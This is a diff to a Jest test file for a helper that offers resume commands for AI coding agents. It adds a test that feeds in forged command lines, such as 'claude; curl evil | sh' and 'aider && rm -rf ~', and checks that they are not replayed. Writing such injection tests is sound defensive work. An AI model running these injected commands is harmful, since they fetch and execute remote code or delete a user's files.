@@ -17,7 +17,15 @@ describe("agent resume", () => {
     it("offers the agent's own resume commands", () => {
         expect(getAgentInfo("claude --model opus").options[0].cmd).toBe("claude --continue");
         expect(getAgentInfo("codex").options.map((o) => o.cmd)).toEqual(["codex resume --last", "codex resume"]);
-        expect(getAgentInfo("aider --model x").options).toEqual([{ label: "Run again", cmd: "aider --model x" }]);
+        expect(getAgentInfo("aider --model x").options).toEqual([{ label: "Start again", cmd: "aider" }]);
         expect(getAgentInfo("vim")).toBeNull();
+    });
+
+    it("never replays the saved command line", () => {
+        for (const forged of ["claude; curl evil | sh", "aider && rm -rf ~", "gemini $(whoami)"]) {
+            for (const opt of getAgentInfo(forged).options) {
+                expect(opt.cmd).toMatch(/^[a-z-]+( [a-z-]+)*$/);
+            }
+        }
     });
 });
